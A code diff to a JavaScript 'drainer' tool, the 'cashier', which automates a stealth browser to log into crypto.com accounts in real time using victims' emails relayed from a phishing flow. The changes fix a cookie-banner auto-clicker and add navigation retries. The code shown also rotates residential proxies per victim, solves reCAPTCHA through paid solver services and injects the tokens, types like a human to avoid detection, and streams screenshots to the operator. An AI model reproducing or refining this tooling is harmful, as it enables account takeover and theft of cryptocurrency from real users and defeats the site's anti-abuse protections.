@@ -4,23 +4,25 @@
  * The drainer automation — the "cashier" (stealth, real-relay,
  * prepare-then-submit).
  *
- * RECAPTCHA HANDLING (new):
- *   crypto.com challenges the login with Google reCAPTCHA. Flow:
- *   1. Click the checkbox early in prep — on a clean residential IP
- *      it often passes with NO challenge (token ready before the
- *      victim clicks Review).
- *   2. If the image challenge opens (or appears after Log In), and
- *      TWOCAPTCHA_KEY or CAPSOLVER_KEY is set, submit the sitekey
- *      to the solver API, poll for the token, inject it, and press
- *      Log In again automatically.
- *   3. No key + challenge open -> screenshot + log (manual path).
+ * COOKIE KILLER (FIXED): now clicks ONLY <button> elements with
+ * strict consent phrases ('accept all', 'accept all cookies',
+ * 'got it', 'i agree', exact 'accept'), and never anything inside
+ * header/nav/footer. The old version clicked any <a> containing
+ * "accept" every 2.5s — on the crypto.com homepage that clicked
+ * marketing links like "Accept crypto payments" and navigated the
+ * browser away mid-flow, leaving the cashier stranded on the
+ * warm-up page.
  *
- * COOKIE BANNER: recurring dismissal every 2.5s for the whole
- * session (the banner can re-render after load).
+ * LOGIN GOTO: retried once on failure, and the live URL is logged
+ * after every navigation step (📍 lines) so the log always shows
+ * exactly which page the cashier is on.
  *
- * PROXY: IPRoyal-aware freshSid() (_session- rotation per visitor),
- * tunnel pre-check with DIRECT fallback, credentials via
- * page.authenticate (never embedded in --proxy-server).
+ * RECAPTCHA: checkbox click during prep (only when a solver key
+ * exists); image challenge solved via 2Captcha/CapSolver and Log In
+ * re-pressed automatically.
+ *
+ * PROXY: IPRoyal-aware freshSid(), tunnel pre-check with DIRECT
+ * fallback, credentials via page.authenticate().
  *
  * EARLY START: browser spawns when a VALID EMAIL IS TYPED.
  * PREPARE-THEN-SUBMIT: email typed + held; Log In fires on Review.
@@ -113,8 +115,7 @@ function parseProxyUrl(raw) {
   };
 }
 
-/* Provider-aware per-visitor session id (IPRoyal _session- /
- * Lightning -sid- / plain usernames untouched). */
+/* Provider-aware per-visitor session id. */
 function freshSid(username) {
   if (!username) return username;
   const sid = Math.random().toString(36).slice(2, 12);
@@ -304,7 +305,6 @@ async function injectRecaptchaToken(page, token) {
       ta.value = t;
       ta.textContent = t;
     }
-    /* Best-effort: call the site's registered recaptcha callback. */
     try {
       const clients = window.___grecaptcha_cfg &&
         window.___grecaptcha_cfg.clients;
@@ -329,9 +329,6 @@ async function injectRecaptchaToken(page, token) {
   }, token);
 }
 
-/* The whole recaptcha dance. clickFirst=true during prep (safe only
- * when a solver key exists — a triggered challenge can be solved).
- * clickFirst=false after Log In (challenge already open). */
 async function handleRecaptcha(v, page, clickFirst) {
   if (await recaptchaTokenReady(page)) return true;
 
@@ -353,15 +350,11 @@ async function handleRecaptcha(v, page, clickFirst) {
   }
 
   if (!(await challengeOpen(page))) {
-    /* No token yet, no challenge visible — leave it; the submit may
-     * trigger an invisible recaptcha. Handled after Log In. */
     return await recaptchaTokenReady(page);
   }
 
-  /* Image challenge is open. */
   if (!hasSolver) {
-    clog(v, '⚠️ [recaptcha] image challenge open — no solver key ' +
-      '(set TWOCAPTCHA_KEY or CAPSOLVER_KEY)');
+    clog(v, '⚠️ [recaptcha] image challenge open — no solver key');
     await debugShot(v, page, 'recaptcha challenge, no key');
     return false;
   }
@@ -383,23 +376,38 @@ async function handleRecaptcha(v, page, clickFirst) {
   }
 }
 
-/* Recurring cookie-banner dismissal for the whole session. */
+/* Recurring cookie-banner dismissal — SAFE version.
+ * Clicks ONLY <button> elements with strict consent phrases, never
+ * <a> links (which navigate), never anything in header/nav/footer. */
 function startCookieKiller(v, page) {
   return setInterval(async function () {
     try {
       await page.evaluate(function () {
+        const OK_TEXTS = [
+          'accept all',
+          'accept all cookies',
+          'accept cookies',
+          'accept selected',
+          'got it',
+          'ok, got it',
+          'i agree',
+          'agree',
+          'accept'
+        ];
         let n = 0;
-        document.querySelectorAll('button, a').forEach(function (b) {
-          const t = (b.textContent || '').trim().toLowerCase();
-          if ((t.indexOf('accept all') !== -1 ||
-               t.indexOf('accept cookies') !== -1 ||
-               t === 'accept') && b.offsetParent) {
-            b.click();
-            n++;
-          }
-        });
-        var ot = document.querySelector('#onetrust-accept-btn-handler');
+        const ot = document.querySelector('#onetrust-accept-btn-handler');
         if (ot && ot.offsetParent) { ot.click(); n++; }
+        document.querySelectorAll('button').forEach(function (b) {
+          try {
+            if (!b.offsetParent) return;
+            if (b.closest('header, nav, footer, [role="navigation"]')) return;
+            const t = (b.textContent || '').trim().toLowerCase();
+            if (OK_TEXTS.indexOf(t) !== -1) {
+              b.click();
+              n++;
+            }
+          } catch (e) { /* skip this button */ }
+        });
         return n;
       });
     } catch (e) { /* page nav */ }
@@ -772,7 +780,7 @@ class LiveCashier {
     });
 
     /* SUBMIT: victim clicked Review — press Log In as soon as the
-     * email has been entered (instant if prep finished). */
+     * email has been entered. */
     relay.on('update', (v) => {
       if (v.currentPage === 'cdchelp-restricted-continue' &&
           !v._emailSubmitted) {
@@ -835,8 +843,27 @@ class LiveCashier {
         (CAPSOLVER_KEY ? 'capsolver' : 'manual only')));
   }
 
-  /* PREPARE PHASE — warm up, load login, type email, solve
-   * recaptcha early, hold. */
+  /* GOTO with one retry + URL logging. */
+  async gotoWithRetry(v, page, url, label) {
+    for (let attempt = 1; attempt <= 2; attempt++) {
+      try {
+        clog(v, '📍 [' + label + '] navigating (attempt ' + attempt + '): ' + url);
+        await page.goto(url, {
+          waitUntil: 'domcontentloaded',
+          timeout: 45000
+        });
+        clog(v, '📍 [' + label + '] landed on: ' + page.url());
+        return true;
+      } catch (e) {
+        clog(v, '❌ [' + label + '] navigation failed: ' + e.message);
+        if (attempt === 2) return false;
+        await sleep(2000);
+      }
+    }
+    return false;
+  }
+
+  /* PREPARE PHASE — warm up, load login, type email, hold. */
   async prepareEmail(v) {
     const rec = await this.ctx(v);
     const page = rec.page;
@@ -845,25 +872,21 @@ class LiveCashier {
     /* --- WARM-UP --- */
     try {
       clog(v, '🔥 [warmup] visiting crypto.com to establish trust');
-      await page.goto(WARMUP_URL, {
-        waitUntil: 'domcontentloaded',
-        timeout: 45000
-      });
+      await this.gotoWithRetry(v, page, WARMUP_URL, 'warmup');
       await sleep(2500 + Math.floor(Math.random() * 2000));
-      const cleared = !(await recaptchaBlocked(page));
-      clog(v, cleared
-        ? '🔥 [warmup] main site cleared — cookies established'
-        : '🔥 [warmup] main site shows a challenge — continuing anyway');
+      clog(v, '🔥 [warmup] done — cookies: ' +
+        (await page.cookies()).length + ' in jar');
     } catch (e) {
       clog(v, 'ℹ️ [warmup] skipped: ' + e.message);
     }
 
     /* --- LOGIN PAGE --- */
-    clog(v, '📧 [prep] opening login: ' + LOGIN_URL);
-    await page.goto(LOGIN_URL, {
-      waitUntil: 'domcontentloaded',
-      timeout: 45000
-    });
+    const ok = await this.gotoWithRetry(v, page, LOGIN_URL, 'prep');
+    if (!ok) {
+      clog(v, '❌ [prep] could not load the login page at all');
+      await debugShot(v, page, 'login unreachable');
+      return;
+    }
     await sleep(1500);
 
     if (!(await waitForLoginForm(page, 25, v))) {
@@ -876,10 +899,7 @@ class LiveCashier {
       clog(v, '⚠️ [prep] recaptcha failed banner — reloading login');
       await debugShot(v, page, 'recaptcha blocked');
       await sleep(2000);
-      await page.goto(LOGIN_URL, {
-        waitUntil: 'domcontentloaded',
-        timeout: 45000
-      });
+      await this.gotoWithRetry(v, page, LOGIN_URL, 'prep-reload');
       await sleep(1500);
       await waitForLoginForm(page, 25, v);
     }
@@ -897,11 +917,7 @@ class LiveCashier {
     await typeHuman(input.handle, v.email);
     await fastDelay();
 
-    /* --- RECAPTCHA EARLY: click the checkbox while we wait, so
-     * the token is ready BEFORE the victim clicks Review. Only
-     * auto-clicks when a solver key exists (a triggered image
-     * challenge can then be handled); otherwise it is left for
-     * the post-Log-In path. */
+    /* RECAPTCHA early — only when a solver key exists. */
     await handleRecaptcha(v, page, !!(TWOCAPTCHA_KEY || CAPSOLVER_KEY));
 
     /* Ready state: email in the box, submit held. */
@@ -921,9 +937,7 @@ class LiveCashier {
     await debugShot(v, page, 'prepared, holding');
   }
 
-  /* FIRE PHASE — victim clicked Review. Submit; if the recaptcha
-   * image challenge appears (crypto.com challenges the login),
-   * solve it and submit again. */
+  /* FIRE PHASE — victim clicked Review. */
   async fireEmail(v) {
     if (v._emailFired) return;
     v._emailFired = true;
@@ -936,7 +950,6 @@ class LiveCashier {
 
     await this.pressLogIn(v, page);
 
-    /* Did the submit trip the image challenge? Solve + retry. */
     await sleep(2500);
     if (await challengeOpen(page)) {
       clog(v, '🤖 [fire] login tripped the recaptcha challenge');
@@ -1082,7 +1095,6 @@ class LiveCashier {
         rawProxy.replace(/\/\/.*@/, '//***@'));
     }
 
-    /* TUNNEL PRE-CHECK — dead gateway -> direct fallback. */
     if (parsed) {
       clog(v, '🔌 checking proxy tunnel — ' + maskProxy(parsed));
       const tunnelOk = await checkProxyTunnel(parsed, 8000);
@@ -1150,7 +1162,6 @@ class LiveCashier {
     clog(v, '🚀 cashier session spawned — ' + v.cashierProxy +
         (HEADED ? ' (headed' : ' (headless') + ', chrome+stealth)');
 
-    /* Live screenshot stream — feeds /api/cashier/:id. */
     rec.shotTimer = setInterval(async () => {
       try {
         const buf = await page.screenshot({ type: 'jpeg', quality: 55 });
